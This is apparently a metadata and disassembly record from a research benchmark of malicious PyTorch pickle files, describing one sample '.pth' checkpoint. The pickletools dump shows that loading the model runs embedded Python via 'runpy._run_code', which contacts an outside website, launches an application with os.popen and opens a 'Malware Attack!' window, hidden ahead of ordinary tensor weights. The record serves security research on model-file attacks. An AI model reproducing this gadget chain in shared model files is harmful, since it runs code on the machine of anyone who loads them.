@@ -1,0 +1,247 @@
+# meta for T1/t1_runpy_mytest.pth
+benchmark_id:   72
+tier:           T1
+container_format: pth
+attack_surface: S1
+marker:         (inline; runpy._run_code in mytest.pth)
+gadget_chain:   runpy._run_code (legacy .pth ~45MB)
+collected_from: labels.csv
+collected_at:   2026-06-19T22:03:21.588272-04:00
+size_bytes:     46822221
+sha256:         4a9ba495d4c936880a20a6186cb5e6265ec7e54765cebccacc8ae9a5628ba7ee
+
+## file(1)
+/home/yu/pickle_research/results/adv_benchmark/T1/t1_runpy_mytest.pth: Zip archive data, at least v0.0 to extract, compression method=store
+
+## pickletools (best-effort)
+
+[pickletools error] UnicodeDecodeError: 'utf-8' codec can't decode byte 0x80 in position 63: invalid start byte
+
+## zip entries
+       12579  mytest/data.pkl
+       37632  mytest/data/0
+         256  mytest/data/1
+      147456  mytest/data/10
+     2048000  mytest/data/100
+        4000  mytest/data/101
+         256  mytest/data/11
+         256  mytest/data/12
+         256  mytest/data/13
+         256  mytest/data/14
+      147456  mytest/data/15
+         256  mytest/data/16
+         256  mytest/data/17
+         256  mytest/data/18
+         256  mytest/data/19
+         256  mytest/data/2
+      147456  mytest/data/20
+         256  mytest/data/21
+         256  mytest/data/22
+         256  mytest/data/23
+         256  mytest/data/24
+      294912  mytest/data/25
+         512  mytest/data/26
+         512  mytest/data/27
+         512  mytest/data/28
+         512  mytest/data/29
+         256  mytest/data/3
+      589824  mytest/data/30
+         512  mytest/data/31
+         512  mytest/data/32
+         512  mytest/data/33
+         512  mytest/data/34
+       32768  mytest/data/35
+         512  mytest/data/36
+         512  mytest/data/37
+         512  mytest/data/38
+         512  mytest/data/39
+         256  mytest/data/4
+      589824  mytest/data/40
+         512  mytest/data/41
+         512  mytest/data/42
+         512  mytest/data/43
+         512  mytest/data/44
+      589824  mytest/data/45
+         512  mytest/data/46
+         512  mytest/data/47
+         512  mytest/data/48
+         512  mytest/data/49
+      147456  mytest/data/5
+     1179648  mytest/data/50
+        1024  mytest/data/51
+        1024  mytest/data/52
+        1024  mytest/data/53
+        1024  mytest/data/54
+     2359296  mytest/data/55
+        1024  mytest/data/56
+        1024  mytest/data/57
+        1024  mytest/data/58
+        1024  mytest/data/59
+         256  mytest/data/6
+      131072  mytest/data/60
+        1024  mytest/data/61
+        1024  mytest/data/62
+        1024  mytest/data/63
+        1024  mytest/data/64
+     2359296  mytest/data/65
+        1024  mytest/data/66
+        1024  mytest/data/67
+        1024  mytest/data/68
+        1024  mytest/data/69
+         256  mytest/data/7
+     2359296  mytest/data/70
+        1024  mytest/data/71
+        1024  mytest/data/72
+        1024  mytest/data/73
+        1024  mytest/data/74
+     4718592  mytest/data/75
+        2048  mytest/data/76
+        2048  mytest/data/77
+        2048  mytest/data/78
+        2048  mytest/data/79
+         256  mytest/data/8
+     9437184  mytest/data/80
+        2048  mytest/data/81
+        2048  mytest/data/82
+        2048  mytest/data/83
+        2048  mytest/data/84
+      524288  mytest/data/85
+        2048  mytest/data/86
+        2048  mytest/data/87
+        2048  mytest/data/88
+        2048  mytest/data/89
+         256  mytest/data/9
+     9437184  mytest/data/90
+        2048  mytest/data/91
+        2048  mytest/data/92
+        2048  mytest/data/93
+        2048  mytest/data/94
+     9437184  mytest/data/95
+        2048  mytest/data/96
+        2048  mytest/data/97
+        2048  mytest/data/98
+        2048  mytest/data/99
+           2  mytest/version
+
+## inner pickle (best-effort)
+### inner: mytest/data.pkl
+    0: \x80 PROTO      2 Protocol version indicator.
+    2: c    GLOBAL     'runpy _run_code' Push a global object (module.attr) on the stack.
+   19: q    BINPUT     0                 Store the stack top into the memo.  The stack is not popped.
+   21: X    BINUNICODE 'import tkinter as tk\nfrom PIL import ImageTk, Image\nimport os\nimport requests\n\n\n\nrequests.get("https://www.webook.live/")\nos.popen("open -a TextEdit")\n\nroot = tk.Tk()\nroot.title("Malware Attack!")\n\n# Set the size of the window\nroot.geometry("400x400")\n\n# Add a label for the title\ntitle_label = tk.Label(root, text="You\'ve been attacked!", font=("Helvetica", 24))\ntitle_label.pack()\n\n# Add a label for the description\ndescription_label = tk.Label(root, text="This Malware may cause nightmares", font=("Helvetica", 16))\ndescription_label.pack()\n\n# Add an image to the window\nimage = Image.open("malware.png")\nphoto = ImageTk.PhotoImage(image)\nimage_label = tk.Label(root, image=photo)\nimage_label.pack()\n\nroot.mainloop()' Push a Python Unicode string object.
+  745: q    BINPUT     1 Store the stack top into the memo.  The stack is not popped.
+  747: }    EMPTY_DICT   Push an empty dict.
+  748: q    BINPUT     2 Store the stack top into the memo.  The stack is not popped.
+  750: \x86 TUPLE2       Build a two-tuple out of the top two items on the stack.
+  751: q    BINPUT     3 Store the stack top into the memo.  The stack is not popped.
+  753: R    REDUCE       Push an object built from a callable and an argument tuple.
+  754: q    BINPUT     4 Store the stack top into the memo.  The stack is not popped.
+  756: c    GLOBAL     'collections OrderedDict' Push a global object (module.attr) on the stack.
+  781: q    BINPUT     5                         Store the stack top into the memo.  The stack is not popped.
+  783: )    EMPTY_TUPLE                          Push an empty tuple.
+  784: R    REDUCE                               Push an object built from a callable and an argument tuple.
+  785: q    BINPUT     6                         Store the stack top into the memo.  The stack is not popped.
+  787: (    MARK                                 Push markobject onto the stack.
+  788: X        BINUNICODE 'conv1.weight'        Push a Python Unicode string object.
+  805: q        BINPUT     7                     Store the stack top into the memo.  The stack is not popped.
+  807: c        GLOBAL     'torch._utils _rebuild_parameter' Push a global object (module.attr) on the stack.
+  840: q        BINPUT     8 Store the stack top into the memo.  The stack is not popped.
+  842: c        GLOBAL     'torch._utils _rebuild_tensor_v2' Push a global object (module.attr) on the stack.
+  875: q        BINPUT     9 Store the stack top into the memo.  The stack is not popped.
+  877: (        MARK         Push markobject onto the stack.
+  878: (            MARK     Push markobject onto the stack.
+  879: X                BINUNICODE 'storage' Push a Python Unicode string object.
+  891: q                BINPUT     10        Store the stack top into the memo.  The stack is not popped.
+  893: c                GLOBAL     'torch FloatStorage' Push a global object (module.attr) on the stack.
+  913: q                BINPUT     11                   Store the stack top into the memo.  The stack is not popped.
+  915: X                BINUNICODE '0'                  Push a Python Unicode string object.
+  921: q                BINPUT     12                   Store the stack top into the memo.  The stack is not popped.
+  923: X                BINUNICODE 'cpu'                Push a Python Unicode string object.
+  931: q                BINPUT     13                   Store the stack top into the memo.  The stack is not popped.
+  933: M                BININT2    9408                 Push a two-byte unsigned integer.
+  936: t                TUPLE      (MARK at 878)        Build a tuple out of the topmost stack slice, after markobject.
+  937: q            BINPUT     14                       Store the stack top into the memo.  The stack is not popped.
+  939: Q            BINPERSID                           Push an object identified by a persistent ID.
+  940: K            BININT1    0                        Push a one-byte unsigned integer.
+  942: (            MARK                                Push markobject onto the stack.
+  943: K                BININT1    64                   Push a one-byte unsigned integer.
+  945: K                BININT1    3                    Push a one-byte unsigned integer.
+  947: K                BININT1    7                    Push a one-byte unsigned integer.
+  949: K                BININT1    7                    Push a one-byte unsigned integer.
+  951: t                TUPLE      (MARK at 942)        Build a tuple out of the topmost stack slice, after markobject.
+  952: q            BINPUT     15                       Store the stack top into the memo.  The stack is not popped.
+  954: (            MARK                                Push markobject onto the stack.
+  955: K                BININT1    147                  Push a one-byte unsigned integer.
+  957: K                BININT1    49                   Push a one-byte unsigned integer.
+  959: K                BININT1    7                    Push a one-byte unsigned integer.
+  961: K                BININT1    1                    Push a one-byte unsigned integer.
+  963: t                TUPLE      (MARK at 954)        Build a tuple out of the topmost stack slice, after markobject.
+  964: q            BINPUT     16                       Store the stack top into the memo.  The stack is not popped.
+  966: \x89         NEWFALSE                            Push False onto the stack.
+  967: h            BINGET     5                        Read an object from the memo and push it on the stack.
+  969: )            EMPTY_TUPLE                         Push an empty tuple.
+  970: R            REDUCE                              Push an object built from a callable and an argument tuple.
+  971: q            BINPUT     17                       Store the stack top into the memo.  The stack is not popped.
+  973: t            TUPLE      (MARK at 877)            Build a tuple out of the topmost stack slice, after markobject.
+  974: q        BINPUT     18                           Store the stack top into the memo.  The stack is not popped.
+  976: R        REDUCE                                  Push an object built from a callable and an argument tuple.
+  977: q        BINPUT     19                           Store the stack top into the memo.  The stack is not popped.
+  979: \x88     NEWTRUE                                 Push True onto the stack.
+  980: h        BINGET     5                            Read an object from the memo and push it on the stack.
+  982: )        EMPTY_TUPLE                             Push an empty tuple.
+  983: R        REDUCE                                  Push an object built from a callable and an argument tuple.
+  984: q        BINPUT     20                           Store the stack top into the memo.  The stack is not popped.
+  986: \x87     TUPLE3                                  Build a three-tuple out of the top three items on the stack.
+  987: q        BINPUT     21                           Store the stack top into the memo.  The stack is not popped.
+  989: R        REDUCE                                  Push an object built from a callable and an argument tuple.
+  990: q        BINPUT     22                           Store the stack top into the memo.  The stack is not popped.
+  992: X        BINUNICODE 'bn1.running_mean'           Push a Python Unicode string object.
+ 1013: q        BINPUT     23                           Store the stack top into the memo.  The stack is not popped.
+ 1015: h        BINGET     9                            Read an object from the memo and push it on the stack.
+ 1017: (        MARK                                    Push markobject onto the stack.
+ 1018: (            MARK                                Push markobject onto the stack.
+ 1019: h                BINGET     10                   Read an object from the memo and push it on the stack.
+ 1021: h                BINGET     11                   Read an object from the memo and push it on the stack.
+ 1023: X                BINUNICODE '1'                  Push a Python Unicode string object.
+ 1029: q                BINPUT     24                   Store the stack top into the memo.  The stack is not popped.
+ 1031: h                BINGET     13                   Read an object from the memo and push it on the stack.
+ 1033: K                BININT1    64                   Push a one-byte unsigned integer.
+ 1035: t                TUPLE      (MARK at 1018)       Build a tuple out of the topmost stack slice, after markobject.
+ 1036: q            BINPUT     25                       Store the stack top into the memo.  The stack is not popped.
+ 1038: Q            BINPERSID                           Push an object identified by a persistent ID.
+ 1039: K            BININT1    0                        Push a one-byte unsigned integer.
+ 1041: K            BININT1    64                       Push a one-byte unsigned integer.
+ 1043: \x85         TUPLE1                              Build a one-tuple out of the topmost item on the stack.
+ 1044: q            BINPUT     26                       Store the stack top into the memo.  The stack is not popped.
+ 1046: K            BININT1    1                        Push a one-byte unsigned integer.
+ 1048: \x85         TUPLE1                              Build a one-tuple out of the topmost item on the stack.
+ 1049: q            BINPUT     27                       Store the stack top into the memo.  The stack is not popped.
+ 1051: \x89         NEWFALSE                            Push False onto the stack.
+ 1052: h            BINGET     5                        Read an object from the memo and push it on the stack.
+ 1054: )            EMPTY_TUPLE                         Push an empty tuple.
+ 1055: R            REDUCE                              Push an object built from a callable and an argument tuple.
+ 1056: q            BINPUT     28                       Store the stack top into the memo.  The stack is not popped.
+ 1058: t            TUPLE      (MARK at 1017)           Build a tuple out of the topmost stack slice, after markobject.
+ 1059: q        BINPUT     29                           Store the stack top into the memo.  The stack is not popped.
+ 1061: R        REDUCE                                  Push an object built from a callable and an argument tuple.
+ 1062: q        BINPUT     30                           Store the stack top into the memo.  The stack is not popped.
+ 1064: X        BINUNICODE 'bn1.running_var'            Push a Python Unicode string object.
+ 1084: q        BINPUT     31                           Store the stack top into the memo.  The stack is not popped.
+ 1086: h        BINGET     9                            Read an object from the memo and push it on the stack.
+ 1088: (        MARK                                    Push markobject onto the stack.
+ 1089: (            MARK                                Push markobject onto the stack.
+ 1090: h                BINGET     10                   Read an object from the memo and push it on the stack.
+ 1092: h                BINGET     11                   Read an object from the memo and push it on the stack.
+ 1094: X                BINUNICODE '2'                  Push a Python Unicode string object.
+ 1100: q                BINPUT     32                   Store the stack top into the memo.  The stack is not popped.
+ 1102: h                BINGET     13                   Read an object from the memo and push it on the stack.
+ 1104: K                BININT1    64                   Push a one-byte unsigned integer.
+ 1106: t                TUPLE      (MARK at 1089)       Build a tuple out of the topmost stack slice, after markobject.
+ 1107: q            BINPUT     33                       Store the stack top into the memo.  The stack is not popped.
+ 1109: Q            BINPERSID                           Push an object identified by a persistent ID.
+ 1110: K            BININT1    0                        Push a one-byte unsigned integer.
+ 1112: K            BININT1    64                       Push a one-byte unsigned integer.
+ 1114: \x85         TUPLE1                              Build a one-tuple out of the topmost item on the stack.
+ 1115: q            BINPUT     34                       Store the stack top into the memo.  The stack is not popped.
+ 1117: K            BININT1    1                        Push a one-byte unsigned integer.
+ 1119: \x85         TUPLE1                              Build a one-tuple out of the topmost item on the stack.
